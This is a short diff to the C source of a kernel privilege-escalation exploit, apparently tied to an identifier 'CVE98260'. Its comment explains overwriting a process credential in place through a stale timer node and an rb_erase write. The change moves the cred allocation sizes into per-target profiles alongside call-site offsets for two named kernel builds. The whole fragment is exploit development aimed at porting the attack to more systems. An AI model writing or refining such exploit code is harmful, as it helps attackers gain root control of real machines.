@@ -26,7 +26,7 @@
  *
  * Instead of pointing the task at a fake cred (exp.c), this stage modifies a
  * real cred in place.  A child execs this binary; the exec allocates a private
- * cred (cred_jar, bytes_req 0xb0, call-site low21 from the profile:
+ * cred (cred_jar, cred_req/cred_alloc, call-site low21 from the profile:
  * 0x19c474 on 11.0.0.109, 0x1935e4 on 11.0.0.117) which is leaked
  * from the kmem trace.  The child blocks on a pipe while the stale timer node
  * is reaped against a payload whose single rb_erase writes
@@ -91,8 +91,8 @@
 #define TIMER_ALLOC       CVE98260_TIMER_ALLOC
 
 #define CRED_SITE_LOW21 (cve98260_active_profile->cred_low21)
-#define CRED_REQ        0xb0ULL
-#define CRED_ALLOC      0xc0ULL
+#define CRED_REQ        (cve98260_active_profile->cred_req)
+#define CRED_ALLOC      (cve98260_active_profile->cred_alloc)
 
 #define CHILD_HELLO 0x52445931
 #define CHILD_MAGIC 0x50474552
